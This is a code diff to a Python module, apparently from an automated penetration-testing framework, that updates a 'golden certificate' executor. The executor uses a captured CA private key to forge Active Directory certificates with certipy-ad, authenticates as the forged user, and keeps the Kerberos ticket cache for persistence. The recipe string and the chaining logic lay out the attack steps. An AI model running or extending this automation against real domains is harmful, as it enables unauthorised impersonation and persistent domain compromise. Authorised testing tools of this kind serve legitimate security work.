@@ -13,8 +13,9 @@ from pathlib import Path
 
 from .. import netresolve, proof, states
 from ..recommend import ParamSpec, values
+from ._credential_common import _SnapshotPath
 from .adcs_esc1 import _RE_AUTH_OK, _RE_CCACHE
-from .base import ValidationExecutor, StepRecord, redact_argv
+from .base import CAP_CCACHE, CAP_PFX, Capability, ValidationExecutor, StepRecord, redact_argv
 from .forge_common import _reauth_identity_ok, _shred
 
 
@@ -29,9 +30,19 @@ class GoldenCertExecutor(ValidationExecutor):
     verified_recipe = True
     pre = frozenset({states.S0_USER_CREDS})
     eff = frozenset({states.S_PERSISTENCE})
-    recipe_ref = ("GOAD-verified CA key backup -> certipy-ad forge -ca-pfx "
+    recipe_ref = ("validated CA key bundle -> certipy-ad forge -ca-pfx "
                   "-upn -sid -crl ldap:/// -> certipy-ad auth -> "
                   "nxc smb --use-kcache (principal-bound Pwn3d)")
+
+    def chain_pre(self, ctx, finding):
+        if getattr(ctx.config, "ca_pfx_path", None):
+            return frozenset({states.S0_USER_CREDS})
+        return frozenset({states.S_CA_SIGNING_KEY})
+
+    def accepts_key(self, ctx, finding, cap):
+        return (cap.channel == CAP_PFX and cap.state == states.S_CA_SIGNING_KEY
+                and cap.value and Path(cap.value).is_file()
+                and cap.domain.casefold() == ctx.config.domain.casefold())
 
     def param_specs(self, ctx, finding):
         e = finding.entity or {}
@@ -61,7 +72,7 @@ class GoldenCertExecutor(ValidationExecutor):
         cfg, v = ctx.config, values(params)
         steps, errors = [], []
         gate = {"classifier": "not_required", "op": None}
-        ca_pfx = getattr(cfg, "ca_pfx_path", None)
+        ca_pfx = (ctx.input_caps or {}).get("pfx") or getattr(cfg, "ca_pfx_path", None)
         if not ca_pfx or not Path(ca_pfx).is_file():
             errors.append("ca_key_unavailable")
             return self._artifact(steps, gate, None, False, errors)
@@ -125,9 +136,23 @@ class GoldenCertExecutor(ValidationExecutor):
                     proof_token=proof.proof_token(self.technique, cfg.domain, upn,
                                                   v["reauth_target"], "authn_success"),
                     extra={"forged_user": upn})
-                return self._artifact(steps, gate, terminal, access, errors)
+                artifact = self._artifact(steps, gate, terminal, access, errors)
+                if access:
+                    artifact["_ccache_bytes"] = cache.read_bytes()
+                    artifact["_forged_principal"] = upn
+                return artifact
             finally:
                 _shred(folder)
+
+    def produced(self, ctx, finding, params, artifact):
+        if not artifact.get("complete") or not artifact.get("_ccache_bytes"):
+            return []
+        if "_ccache_snapshot" not in artifact:
+            artifact["_ccache_snapshot"] = _SnapshotPath(artifact["_ccache_bytes"], "ccache")
+        return [Capability(state=states.S_PERSISTENCE, channel=CAP_CCACHE,
+                           value=artifact["_ccache_snapshot"],
+                           principal=artifact.get("_forged_principal"),
+                           domain=ctx.config.domain, source_technique=self.technique)]
 
     @staticmethod
     def _artifact(steps, gate, terminal, complete, errors):
